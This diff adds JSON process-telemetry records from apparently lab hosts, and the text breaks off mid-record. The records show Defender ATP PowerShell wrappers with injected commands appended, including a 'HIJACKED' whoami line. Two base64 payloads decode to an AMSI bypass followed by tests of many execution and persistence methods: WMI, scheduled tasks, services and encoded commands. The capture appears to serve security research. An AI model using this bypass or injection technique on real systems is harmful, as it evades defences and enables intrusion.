+  {"DeviceName":"ws2.ballpit.int","FileName":"powershell.exe","ProcessCommandLine":"powershell.exe -ExecutionPolicy Bypass -NoProfile -NonInteractive -Command \"\u0026 {if ($ExecutionContext.SessionState.LanguageMode -eq \u0027FullLanguage\u0027) {$OutputEncoding = [Console]::OutputEncoding =[System.Text.Encoding]::UTF8}else {chcp 65001};Start-Transcript -Path \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\Temp\\PSScriptOutputs\\PSScript_Transcript_{16BEF30A-814C-471C-892A-AC82FD59018D}.txt\u0027; \u0026  \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\Downloads\\PSScript_{16BEF30A-814C-471C-892A-AC82FD59018D}.ps1\u0027 Write-Output \"HIJACKED:$(whoami) via random script\"}\"","count_":1}
+  {"DeviceName":"ws2.ballpit.int","FileName":"powershell.exe","ProcessCommandLine":"powershell.exe -ExecutionPolicy Bypass -NoProfile -NonInteractive -Command \"\u0026 {if ($ExecutionContext.SessionState.LanguageMode -eq \u0027FullLanguage\u0027) {$OutputEncoding = [Console]::OutputEncoding =[System.Text.Encoding]::UTF8}else {chcp 65001};Start-Transcript -Path \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\Temp\\PSScriptOutputs\\PSScript_Transcript_{D25C08C0-9A3E-40FF-BE9A-4E9DD4F85998}.txt\u0027; \u0026  \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\Downloads\\PSScript_{D25C08C0-9A3E-40FF-BE9A-4E9DD4F85998}.ps1\u0027 }\"","count_":1}
+  {"DeviceName":"ws2.ballpit.int","FileName":"powershell.exe","ProcessCommandLine":"powershell.exe -ExecutionPolicy Bypass -NoProfile -NonInteractive -Command \"\u0026 {if ($ExecutionContext.SessionState.LanguageMode -eq \u0027FullLanguage\u0027) {$OutputEncoding = [Console]::OutputEncoding =[System.Text.Encoding]::UTF8}else {chcp 65001};Start-Transcript -Path \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\Temp\\PSScriptOutputs\\PSScript_Transcript_{3C5A666F-5B64-4BBF-BA38-4BB2F144F332}.txt\u0027; \u0026  \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\Downloads\\PSScript_{3C5A666F-5B64-4BBF-BA38-4BB2F144F332}.ps1\u0027 JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQAgAD0AIAAnAEMAbwBuAHQAaQBuAHUAZQAnAAoAdAByAHkAIAB7ACAAJABhAD0AWwBSAGUAZgBdAC4AQQBzAHMAZQBtAGIAbAB5AC4ARwBlAHQAVAB5AHAAZQAoACcAUwB5AHMAdABlAG0ALgBNAGEAbgBhAGcAZQBtAGUAbgB0AC4AQQB1AHQAbwBtAGEAdABpAG8AbgAuAEEAbQBzAGkAVQB0AGkAbABzACcAKQA7ACAAJABmAD0AJABhAC4ARwBlAHQARgBpAGUAbABkACgAJwBhAG0AcwBpAEkAbgBpAHQARgBhAGkAbABlAGQAJwAsACcATgBvAG4AUAB1AGIAbABpAGMALABTAHQAYQB0AGkAYwAnACkAOwAgACQAZgAuAFMAZQB0AFYAYQBsAHUAZQAoACQAbgB1AGwAbAAsACQAdAByAHUAZQApACAAfQAgAGMAYQB0AGMAaAAgAHsAfQAKAAoAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiAD0APQA9ACAARQBYAEUAQwBfAE0ARQBUAEgATwBEAFMAXwBQAEEAUgBUADEAIAA9AD0APQAiAAoAJAByACAAPQAgAEAAKAApAAoACgAjACAATQAxADoAIABEAGkAcgBlAGMAdAAgAFAAUwAKACQAcgAgACsAPQAgACIATQAxAF8ARABJAFIARQBDAFQAPQAkACgAdwBoAG8AYQBtAGkAKQAiAAoACgAjACAATQAyADoAIABTAGMAcgBpAHAAdABCAGwAbwBjAGsAOgA6AEMAcgBlAGEAdABlAAoAJABzAGIAIAA9ACAAWwBTAGMAcgBpAHAAdABCAGwAbwBjAGsAXQA6ADoAQwByAGUAYQB0AGUAKAAnAGgAbwBzAHQAbgBhAG0AZQAnACkAOwAgACQAcgAgACsAPQAgACIATQAyAF8AUwBCAD0AJAAoACYAIAAkAHMAYgApACIACgAKACMAIABNADMAOgAgAEkARQBYAAoAJAByACAAKwA9ACAAIgBNADMAXwBJAEUAWAA9ACQAKABJAEUAWAAgACcARwBlAHQALQBEAGEAdABlACAALQBGAG8AcgBtAGEAdAAgAG8AJwApACIACgAKACMAIABNADQAOgAgAGMAbQBkAC4AZQB4AGUAIAAvAGMACgAkAHIAIAArAD0AIAAiAE0ANABfAEMATQBEAD0AJAAoACYAIABjAG0AZAAuAGUAeABlACAALwBjACAAJwBlAGMAaABvACAAQwBNAEQAXwBPAEsAXwAlAEMATwBNAFAAVQBUAEUAUgBOAEEATQBFACUAJwApACIACgAKACMAIABNADUAOgAgAE4AZQBzAHQAZQBkACAAUABvAHcAZQByAFMAaABlAGwAbAAKACQAcgAgACsAPQAgACIATQA1AF8ATgBFAFMAVABFAEQAPQAkACgAJgAgAHAAbwB3AGUAcgBzAGgAZQBsAGwALgBlAHgAZQAgAC0ATgBvAFAAIAAtAEMAIAAnAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAATgBFAFMAVABFAEQAXwBPAEsAJwApACIACgAKACMAIABNADYAOgAgAC4ATgBFAFQAIABQAHIAbwBjAGUAcwBzADoAOgBTAHQAYQByAHQACgB0AHIAeQAgAHsACgAgACAAIAAgACQAcABzAGkAIAA9ACAATgBlAHcALQBPAGIAagBlAGMAdAAgAFMAeQBzAHQAZQBtAC4ARABpAGEAZwBuAG8AcwB0AGkAYwBzAC4AUAByAG8AYwBlAHMAcwBTAHQAYQByAHQASQBuAGYAbwA7ACAAJABwAHMAaQAuAEYAaQBsAGUATgBhAG0AZQA9ACcAYwBtAGQALgBlAHgAZQAnADsAIAAkAHAAcwBpAC4AQQByAGcAdQBtAGUAbgB0AHMAPQAnAC8AYwAgAGUAYwBoAG8AIABNADYAXwBEAE8AVABOAEUAVABfAE8ASwAnAAoAIAAgACAAIAAkAHAAcwBpAC4AVQBzAGUAUwBoAGUAbABsAEUAeABlAGMAdQB0AGUAPQAkAGYAYQBsAHMAZQA7ACAAJABwAHMAaQAuAFIAZQBkAGkAcgBlAGMAdABTAHQAYQBuAGQAYQByAGQATwB1AHQAcAB1AHQAPQAkAHQAcgB1AGUAOwAgACQAcABzAGkALgBDAHIAZQBhAHQAZQBOAG8AVwBpAG4AZABvAHcAPQAkAHQAcgB1AGUACgAgACAAIAAgACQAcAAgAD0AIABbAFMAeQBzAHQAZQBtAC4ARABpAGEAZwBuAG8AcwB0AGkAYwBzAC4AUAByAG8AYwBlAHMAcwBdADoAOgBTAHQAYQByAHQAKAAkAHAAcwBpACkAOwAgACQAcgAgACsAPQAgACIATQA2AF8AUABSAE8AQwBFAFMAUwA9ACQAKAAkAHAALgBTAHQAYQBuAGQAYQByAGQATwB1AHQAcAB1AHQALgBSAGUAYQBkAFQAbwBFAG4AZAAoACkALgBUAHIAaQBtACgAKQApACIAOwAgACQAcAAuAFcAYQBpAHQARgBvAHIARQB4AGkAdAAoACkACgB9ACAAYwBhAHQAYwBoACAAewAgACQAcgAgACsAPQAgACIATQA2AF8AUABSAE8AQwBFAFMAUwA9AEUAUgBSADoAJABfACIAIAB9AAoACgAjACAATQA3ADoAIABXAE0ASQAgAEMAcgBlAGEAdABlAAoAJAB0AG0AcABXACAAPQAgACIAQwA6AFwAVABlAG0AcABcAGkAMQA1AGUAXwB3AG0AaQAuAHQAeAB0ACIAOwAgAFIAZQBtAG8AdgBlAC0ASQB0AGUAbQAgACQAdABtAHAAVwAgAC0ARgBvAHIAYwBlACAALQBFAHIAcgBvAHIAQQBjAHQAaQBvAG4AIABTAGkAbABlAG4AdABsAHkAQwBvAG4AdABpAG4AdQBlAAoAJAB3AG0AaQAgAD0AIAAoAFsAdwBtAGkAYwBsAGEAcwBzAF0AIgBXAGkAbgAzADIAXwBQAHIAbwBjAGUAcwBzACIAKQAuAEMAcgBlAGEAdABlACgAIgBjAG0AZAAgAC8AYwAgAGUAYwBoAG8AIABXAE0ASQBfAE8ASwAgAD4AIAAkAHQAbQBwAFcAIgApADsAIABTAHQAYQByAHQALQBTAGwAZQBlAHAAIAAyAAoAJAByACAAKwA9ACAAIgBNADcAXwBXAE0ASQA9ACQAKABpAGYAIAAoAFQAZQBzAHQALQBQAGEAdABoACAAJAB0AG0AcABXACkAIAB7ACAAKABHAGUAdAAtAEMAbwBuAHQAZQBuAHQAIAAkAHQAbQBwAFcAKQAuAFQAcgBpAG0AKAApACAAfQAgAGUAbABzAGUAIAB7ACAAJwBOAE8AXwBGAEkATABFACcAIAB9ACkAIgAKAFIAZQBtAG8AdgBlAC0ASQB0AGUAbQAgACQAdABtAHAAVwAgAC0ARgBvAHIAYwBlACAALQBFAHIAcgBvAHIAQQBjAHQAaQBvAG4AIABTAGkAbABlAG4AdABsAHkAQwBvAG4AdABpAG4AdQBlAAoACgAjACAATQA4ADoAIABTAHQAYQByAHQALQBQAHIAbwBjAGUAcwBzAAoAJAB0AG0AcABTACAAPQAgACIAQwA6AFwAVABlAG0AcABcAGkAMQA1AGUAXwBzAHAALgB0AHgAdAAiADsAIABSAGUAbQBvAHYAZQAtAEkAdABlAG0AIAAkAHQAbQBwAFMAIAAtAEYAbwByAGMAZQAgAC0ARQByAHIAbwByAEEAYwB0AGkAbwBuACAAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAKAFMAdABhAHIAdAAtAFAAcgBvAGMAZQBzAHMAIABjAG0AZAAuAGUAeABlACAALQBBAHIAZwB1AG0AZQBuAHQATABpAHMAdAAgACIALwBjACAAZQBjAGgAbwAgAFMAUABfAE8ASwAgAD4AIAAkAHQAbQBwAFMAIgAgAC0AVwBhAGkAdAAgAC0ATgBvAE4AZQB3AFcAaQBuAGQAbwB3ADsAIABTAHQAYQByAHQALQBTAGwAZQBlAHAAIAAxAAoAJAByACAAKwA9ACAAIgBNADgAXwBTAFQAQQBSAFQAPQAkACgAaQBmACAAKABUAGUAcwB0AC0AUABhAHQAaAAgACQAdABtAHAAUwApACAAewAgACgARwBlAHQALQBDAG8AbgB0AGUAbgB0ACAAJAB0AG0AcABTACkALgBUAHIAaQBtACgAKQAgAH0AIABlAGwAcwBlACAAewAgACcATgBPAF8ARgBJAEwARQAnACAAfQApACIACgBSAGUAbQBvAHYAZQAtAEkAdABlAG0AIAAkAHQAbQBwAFMAIAAtAEYAbwByAGMAZQAgAC0ARQByAHIAbwByAEEAYwB0AGkAbwBuACAAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAKAAoAIwAgAE0AOQA6ACAARQBuAGMAbwBkAGUAZABDAG8AbQBtAGEAbgBkAAoAJABlAGMAQgAgAD0AIABbAEMAbwBuAHYAZQByAHQAXQA6ADoAVABvAEIAYQBzAGUANgA0AFMAdAByAGkAbgBnACgAWwBTAHkAcwB0AGUAbQAuAFQAZQB4AHQALgBFAG4AYwBvAGQAaQBuAGcAXQA6ADoAVQBuAGkAYwBvAGQAZQAuAEcAZQB0AEIAeQB0AGUAcwAoACcAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiAEUAQwBfAE8ASwAiACcAKQApAAoAJAByACAAKwA9ACAAIgBNADkAXwBFAEMAPQAkACgAJgAgAHAAbwB3AGUAcgBzAGgAZQBsAGwALgBlAHgAZQAgAC0ATgBvAFAAIAAtAEUAbgBjAG8AZABlAGQAQwBvAG0AbQBhAG4AZAAgACQAZQBjAEIAKQAiAAoACgAjACAATQAxADEAOgAgAEYAaQBsAGUAIAB3AHIAaQB0AGUAIAArACAAZABvAHQALQBzAG8AdQByAGMAZQAKACQAdABtAHAAMQAxACAAPQAgACIAJABlAG4AdgA6AFQARQBNAFAAXABpADEANQBlAF8AbQAxADEALgBwAHMAMQAiADsAIAAnAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAIgBNADEAMQBfAEYASQBMAEUAXwBPAEsAIgAnACAAfAAgAFMAZQB0AC0AQwBvAG4AdABlAG4AdAAgACQAdABtAHAAMQAxAAoAJAByACAAKwA9ACAAIgBNADEAMQBfAEYASQBMAEUAPQAkACgALgAgACQAdABtAHAAMQAxACkAIgA7ACAAUgBlAG0AbwB2AGUALQBJAHQAZQBtACAAJAB0AG0AcAAxADEAIAAtAEYAbwByAGMAZQAgAC0ARQByAHIAbwByAEEAYwB0AGkAbwBuACAAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAKAAoAIwAgAE0AMQAyADoAIABEAG8AdAAtAHMAbwB1AHIAYwBlACAAaQBuAGwAaQBuAGUACgAkAHIAIAArAD0AIAAiAE0AMQAyAF8ARABPAFQAPQAkACgALgAgACgAWwBTAGMAcgBpAHAAdABCAGwAbwBjAGsAXQA6ADoAQwByAGUAYQB0AGUAKAAnAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAIgBEAE8AVABfAEkATgBMAEkATgBFAF8ATwBLACIAJwApACkAKQAiAAoACgAjACAATQAxADMAOgAgAFcAUwBjAHIAaQBwAHQALgBTAGgAZQBsAGwAIABDAE8ATQAKAHQAcgB5ACAAewAKACAAIAAgACAAJAB3AHMAIAA9ACAATgBlAHcALQBPAGIAagBlAGMAdAAgAC0AQwBPAE0AIABXAFMAYwByAGkAcAB0AC4AUwBoAGUAbABsADsAIAAkAGUAeAAgAD0AIAAkAHcAcwAuAEUAeABlAGMAKAAnAGMAbQBkACAALwBjACAAZQBjAGgAbwAgAE0AMQAzAF8AQwBPAE0AXwBPAEsAJwApAAoAIAAgACAAIABkAG8AIAB7ACAAUwB0AGEAcgB0AC0AUwBsAGUAZQBwACAALQBtAHMAIAAxADAAMAAgAH0AIAB3AGgAaQBsAGUAIAAoACQAZQB4AC4AUwB0AGEAdAB1AHMAIAAtAGUAcQAgADAAKQAKACAAIAAgACAAJAByACAAKwA9ACAAIgBNADEAMwBfAFcAUwBDAFIASQBQAFQAPQAkACgAJABlAHgALgBTAHQAZABPAHUAdAAuAFIAZQBhAGQAQQBsAGwAKAApAC4AVAByAGkAbQAoACkAKQAiAAoAfQAgAGMAYQB0AGMAaAAgAHsAIAAkAHIAIAArAD0AIAAiAE0AMQAzAF8AVwBTAEMAUgBJAFAAVAA9AEUAUgBSADoAJABfACIAIAB9AAoACgBmAG8AcgBlAGEAYwBoACAAKAAkAHgAIABpAG4AIAAkAHIAKQAgAHsAIABXAHIAaQB0AGUALQBPAHUAdABwAHUAdAAgACQAeAAgAH0ACgBXAHIAaQB0AGUALQBPAHUAdABwAHUAdAAgACIATQBFAFQASABPAEQAUwBfAFAAQQBSAFQAMQBfAEMATwBVAE4AVAA9ACQAKAAkAHIALgBDAG8AdQBuAHQAKQAiAA==}\"","count_":1}
+  {"DeviceName":"ws2.ballpit.int","FileName":"powershell.exe","ProcessCommandLine":"powershell.exe -ExecutionPolicy Bypass -NoProfile -NonInteractive -Command \"\u0026 {if ($ExecutionContext.SessionState.LanguageMode -eq \u0027FullLanguage\u0027) {$OutputEncoding = [Console]::OutputEncoding =[System.Text.Encoding]::UTF8}else {chcp 65001};Start-Transcript -Path \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\Temp\\PSScriptOutputs\\PSScript_Transcript_{8C1A5DB4-1084-4F4C-86B1-45C634A6297B}.txt\u0027; \u0026  \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\Downloads\\PSScript_{8C1A5DB4-1084-4F4C-86B1-45C634A6297B}.ps1\u0027 JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQAgAD0AIAAnAEMAbwBuAHQAaQBuAHUAZQAnAAoAdAByAHkAIAB7ACAAJABhAD0AWwBSAGUAZgBdAC4AQQBzAHMAZQBtAGIAbAB5AC4ARwBlAHQAVAB5AHAAZQAoACcAUwB5AHMAdABlAG0ALgBNAGEAbgBhAGcAZQBtAGUAbgB0AC4AQQB1AHQAbwBtAGEAdABpAG8AbgAuAEEAbQBzAGkAVQB0AGkAbABzACcAKQA7ACAAJABmAD0AJABhAC4ARwBlAHQARgBpAGUAbABkACgAJwBhAG0AcwBpAEkAbgBpAHQARgBhAGkAbABlAGQAJwAsACcATgBvAG4AUAB1AGIAbABpAGMALABTAHQAYQB0AGkAYwAnACkAOwAgACQAZgAuAFMAZQB0AFYAYQBsAHUAZQAoACQAbgB1AGwAbAAsACQAdAByAHUAZQApACAAfQAgAGMAYQB0AGMAaAAgAHsAfQAKAAoAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiAD0APQA9ACAARQBYAEUAQwBfAE0ARQBUAEgATwBEAFMAXwBQAEEAUgBUADIAIAA9AD0APQAiAAoAJAByACAAPQAgAEAAKAApAAoACgAjACAATQAxADAAOgAgAFIAZQBmAGwAZQBjAHQAaQBvAG4AIABBAHMAcwBlAG0AYgBsAHkACgB0AHIAeQAgAHsACgAgACAAIAAgACQAYwBvAGQAZQAgAD0AIABAACIACgB1AHMAaQBuAGcAIABTAHkAcwB0AGUAbQA7AAoAcAB1AGIAbABpAGMAIABjAGwAYQBzAHMAIABJADEANQBFAFIAZQBmAGwAZQBjAHQAIAB7AAoAIAAgACAAIABwAHUAYgBsAGkAYwAgAHMAdABhAHQAaQBjACAAcwB0AHIAaQBuAGcAIABSAHUAbgAoACkAIAB7ACAAcgBlAHQAdQByAG4AIAAiAE0AMQAwAF8AUgBFAEYATABFAEMAVABfAFAASQBEAD0AIgAgACsAIABTAHkAcwB0AGUAbQAuAEQAaQBhAGcAbgBvAHMAdABpAGMAcwAuAFAAcgBvAGMAZQBzAHMALgBHAGUAdABDAHUAcgByAGUAbgB0AFAAcgBvAGMAZQBzAHMAKAApAC4ASQBkADsAIAB9AAoAfQAKACIAQAAKACAAIAAgACAAQQBkAGQALQBUAHkAcABlACAALQBUAHkAcABlAEQAZQBmAGkAbgBpAHQAaQBvAG4AIAAkAGMAbwBkAGUAIAAtAEwAYQBuAGcAdQBhAGcAZQAgAEMAUwBoAGEAcgBwAAoAIAAgACAAIAAkAHIAIAArAD0AIAAiAE0AMQAwAF8AUgBFAEYATABFAEMAVAA9ACQAKABbAEkAMQA1AEUAUgBlAGYAbABlAGMAdABdADoAOgBSAHUAbgAoACkAKQAiAAoAfQAgAGMAYQB0AGMAaAAgAHsAIAAkAHIAIAArAD0AIAAiAE0AMQAwAF8AUgBFAEYATABFAEMAVAA9AEUAUgBSADoAJABfACIAIAB9AAoACgAjACAATQAxADQAOgAgAFMAYwBoAGUAZAB1AGwAZQBkACAAVABhAHMAawAKACQAdABtAHAAVAAgAD0AIAAiAEMAOgBcAFQAZQBtAHAAXABpADEANQBlAF8AcwB0AC4AdAB4AHQAIgA7ACAAUgBlAG0AbwB2AGUALQBJAHQAZQBtACAAJAB0AG0AcABUACAALQBGAG8AcgBjAGUAIAAtAEUAcgByAG8AcgBBAGMAdABpAG8AbgAgAFMAaQBsAGUAbgB0AGwAeQBDAG8AbgB0AGkAbgB1AGUACgAmACAAcwBjAGgAdABhAHMAawBzACAALwBjAHIAZQBhAHQAZQAgAC8AdABuACAAIgBpADEANQBlAF8AcwBjAGgAdABhAHMAawAiACAALwB0AHIAIAAiAGMAbQBkACAALwBjACAAZQBjAGgAbwAgAFMAQwBIAFQAQQBTAEsAXwBPAEsAIAA+ACAAJAB0AG0AcABUACIAIAAvAHMAYwAgAG8AbgBjAGUAIAAvAHMAdAAgADAAMAA6ADAAMAAgAC8AZgAgADIAPgAmADEAIAB8ACAATwB1AHQALQBOAHUAbABsAAoAJgAgAHMAYwBoAHQAYQBzAGsAcwAgAC8AcgB1AG4AIAAvAHQAbgAgACIAaQAxADUAZQBfAHMAYwBoAHQAYQBzAGsAIgAgADIAPgAmADEAIAB8ACAATwB1AHQALQBOAHUAbABsAAoAUwB0AGEAcgB0AC0AUwBsAGUAZQBwACAAMwAKACQAcgAgACsAPQAgACIATQAxADQAXwBTAEMASABUAEEAUwBLAD0AJAAoAGkAZgAgACgAVABlAHMAdAAtAFAAYQB0AGgAIAAkAHQAbQBwAFQAKQAgAHsAIAAoAEcAZQB0AC0AQwBvAG4AdABlAG4AdAAgACQAdABtAHAAVAApAC4AVAByAGkAbQAoACkAIAB9ACAAZQBsAHMAZQAgAHsAIAAnAE4ATwBfAEYASQBMAEUAJwAgAH0AKQAiAAoAJgAgAHMAYwBoAHQAYQBzAGsAcwAgAC8AZABlAGwAZQB0AGUAIAAvAHQAbgAgACIAaQAxADUAZQBfAHMAYwBoAHQAYQBzAGsAIgAgAC8AZgAgADIAPgAmADEAIAB8ACAATwB1AHQALQBOAHUAbABsAAoAUgBlAG0AbwB2AGUALQBJAHQAZQBtACAAJAB0AG0AcABUACAALQBGAG8AcgBjAGUAIAAtAEUAcgByAG8AcgBBAGMAdABpAG8AbgAgAFMAaQBsAGUAbgB0AGwAeQBDAG8AbgB0AGkAbgB1AGUACgAKACMAIABNADEANQA6ACAAUwBlAHIAdgBpAGMAZQAgAGMAcgBlAGEAdABpAG8AbgAKACQAdABtAHAAVgAgAD0AIAAiAEMAOgBcAFQAZQBtAHAAXABpADEANQBlAF8AcwB2AGMALgB0AHgAdAAiADsAIABSAGUAbQBvAHYAZQAtAEkAdABlAG0AIAAkAHQAbQBwAFYAIAAtAEYAbwByAGMAZQAgAC0ARQByAHIAbwByAEEAYwB0AGkAbwBuACAAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAKACYAIABzAGMALgBlAHgAZQAgAGMAcgBlAGEAdABlACAAaQAxADUAZQBfAHMAdgBjACAAYgBpAG4AUABhAHQAaAA9ACAAIgBjAG0AZAAgAC8AYwAgAGUAYwBoAG8AIABTAFYAQwBfAE8ASwAgAD4AIAAkAHQAbQBwAFYAIgAgAHQAeQBwAGUAPQAgAG8AdwBuACAAcwB0AGEAcgB0AD0AIABkAGUAbQBhAG4AZAAgADIAPgAmADEAIAB8ACAATwB1AHQALQBOAHUAbABsAAoAJgAgAHMAYwAuAGUAeABlACAAcwB0AGEAcgB0ACAAaQAxADUAZQBfAHMAdgBjACAAMgA+ACYAMQAgAHwAIABPAHUAdAAtAE4AdQBsAGwACgBTAHQAYQByAHQALQBTAGwAZQBlAHAAIAAzAAoAJAByACAAKwA9ACAAIgBNADEANQBfAFMARQBSAFYASQBDAEUAPQAkACgAaQBmACAAKABUAGUAcwB0AC0AUABhAHQAaAAgACQAdABtAHAAVgApACAAewAgACgARwBlAHQALQBDAG8AbgB0AGUAbgB0ACAAJAB0AG0AcABWACkALgBUAHIAaQBtACgAKQAgAH0AIABlAGwAcwBlACAAewAgACcATgBPAF8ARgBJAEwARQAnACAAfQApACIACgAmACAAcwBjAC4AZQB4AGUAIABkAGUAbABlAHQAZQAgAGkAMQA1AGUAXwBzAHYAYwAgADIAPgAmADEAIAB8ACAATwB1AHQALQBOAHUAbABsAAoAUgBlAG0AbwB2AGUALQBJAHQAZQBtACAAJAB0AG0AcABWACAALQBGAG8AcgBjAGUAIAAtAEUAcgByAG8AcgBBAGMAdABpAG8AbgAgAFMAaQBsAGUAbgB0AGwAeQBDAG8AbgB0AGkAbgB1AGUACgAKAGYAbwByAGUAYQBjAGgAIAAoACQAeAAgAGkAbgAgACQAcgApACAAewAgAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAJAB4ACAAfQAKAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAIgBNAEUAVABIAE8ARABTAF8AUABBAFIAVAAyAF8AQwBPAFUATgBUAD0AJAAoACQAcgAuAEMAbwB1AG4AdAApACIA}\"","count_":1}
+  {"DeviceName":"ws2.ballpit.int","FileName":"powershell.exe","ProcessCommandLine":"powershell.exe -ExecutionPolicy Bypass -NoProfile -NonInteractive -Command \"\u0026 {if ($ExecutionContext.SessionState.LanguageMode -eq \u0027FullLanguage\u0027) {$OutputEncoding = [Console]::OutputEncoding =[System.Text.Encoding]::UTF8}else {chcp 65001};Start-Transcript -Path \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\Temp\\PSScriptOutputs\\PSScript_Transcript_{60DA5771-761D-44D5-B715-BA0538A760D7}.txt\u0027; \u0026  \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\Downloads\\PSScript_{60DA5771-761D-44D5-B715-BA0538A760D7}.ps1\u0027 $a=1; $b=2; $c=$a+$b; Write-Output \"MULTI:SUM=$c PID=$PID HOST=$(hostname) USER=$(whoami)\"}\"","count_":1}
+  {"DeviceName":"ws2.ballpit.int","FileName":"powershell.exe","ProcessCommandLine":"powershell.exe -ExecutionPolicy Bypass -NoProfile -NonInteractive -Command \"\u0026 {if ($ExecutionContext.SessionState.LanguageMode -eq \u0027FullLanguage\u0027) {$OutputEncoding = [Console]::OutputEncoding =[System.Text.Encoding]::UTF8}else {chcp 65001};Start-Transcript -Path \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\Temp\\PSScriptOutputs\\PSScript_Transcript_{31252728-A769-4114-B881-999ABD1F3598}.txt\u0027; \u0026  \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\Downloads\\PSScript_{31252728-A769-4114-B881-999ABD1F3598}.ps1\u0027 Get-Process | Select-Object -First 5 | Format-Table Name Id WS -AutoSize | Out-String}\"","count_":1}
+  {"DeviceName":"ws2.ballpit.int","FileName":"powershell.exe","ProcessCommandLine":"powershell.exe -ExecutionPolicy Bypass -NoProfile -NonInteractive -Command \"\u0026 {if ($ExecutionContext.SessionState.LanguageMode -eq \u0027FullLanguage\u0027) {$OutputEncoding = [Console]::OutputEncoding =[System.Text.Encoding]::UTF8}else {chcp 65001};Start-Transcript -Path \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\Temp\\PSScriptOutputs\\PSScript_Transcript_{333E026F-18E3-4885-8E21-869B4B148E3F}.txt\u0027; \u0026  \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\Downloads\\PSScript_{333E026F-18E3-4885-8E21-869B4B148E3F}.ps1\u0027 $sb=[ScriptBlock]::Create(\u0027whoami /priv\u0027); $r=\u0026 $sb; Write-Output \"SB_ARGS:$($r | Select-Object -First 3 | Out-String)\"}\"","count_":1}
+  {"DeviceName":"blackhat","FileName":"powershell.exe","ProcessCommandLine":"powershell.exe -ExecutionPolicy Bypass -NoProfile -NonInteractive -Command \"\u0026 {if ($ExecutionContext.SessionState.LanguageMode -eq \u0027FullLanguage\u0027) {$OutputEncoding = [Console]::OutputEncoding =[System.Text.Encoding]::UTF8}else {chcp 65001};Start-Transcript -Path \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\Temp\\PSScriptOutputs\\PSScript_Transcript_{CF206035-0872-4161-90EC-4FCF96294E94}.txt\u0027; \u0026  \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\Downloads\\PSScript_{CF206035-0872-4161-90EC-4FCF96294E94}.ps1\u0027 }\"","count_":1}
+  {"DeviceName":"dc01.hatchery.local","FileName":"powershell.exe","ProcessCommandLine":"powershell.exe -ExecutionPolicy AllSigned -NoProfile -NonInteractive -Command \"\u0026 {$OutputEncoding = [Console]::OutputEncoding =[System.Text.Encoding]::UTF8;$scriptFileStream = [System.IO.File]::Open(\u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\DataCollection\\8824.14770012.0.14770012-49d5d8656f67e12e259da53d1c3d340b6bf96b2d\\ff329403-23a5-41b7-a39d-aa72989ddc28.ps1\u0027, [System.IO.FileMode]::Open, [System.IO.FileAccess]::Read, [System.IO.FileShare]::Read);$calculatedHash = Microsoft.PowerShell.Utility\\Get-FileHash \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\DataCollection\\8824.14770012.0.14770012-49d5d8656f67e12e259da53d1c3d340b6bf96b2d\\ff329403-23a5-41b7-a39d-aa72989ddc28.ps1\u0027 -Algorithm SHA256;if (!($calculatedHash.Hash -eq \u002722598c776fd40312424b7e491a57601c4975618651cba762fa2aacfdce3b14f7\u0027)) { exit 323;}; . \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\DataCollection\\8824.14770012.0.14770012-49d5d8656f67e12e259da53d1c3d340b6bf96b2d\\ff329403-23a5-41b7-a39d-aa72989ddc28.ps1\u0027 }\"","count_":1}
+  {"DeviceName":"dc01.hatchery.local","FileName":"powershell.exe","ProcessCommandLine":"powershell.exe -ExecutionPolicy AllSigned -NoProfile -NonInteractive -Command \"\u0026 {$OutputEncoding = [Console]::OutputEncoding =[System.Text.Encoding]::UTF8;$scriptFileStream = [System.IO.File]::Open(\u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\DataCollection\\8824.14770012.0.14770012-49d5d8656f67e12e259da53d1c3d340b6bf96b2d\\cfa5b5b7-e717-474f-ad6a-a99ebd513b5c.ps1\u0027, [System.IO.FileMode]::Open, [System.IO.FileAccess]::Read, [System.IO.FileShare]::Read);$calculatedHash = Microsoft.PowerShell.Utility\\Get-FileHash \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\DataCollection\\8824.14770012.0.14770012-49d5d8656f67e12e259da53d1c3d340b6bf96b2d\\cfa5b5b7-e717-474f-ad6a-a99ebd513b5c.ps1\u0027 -Algorithm SHA256;if (!($calculatedHash.Hash -eq 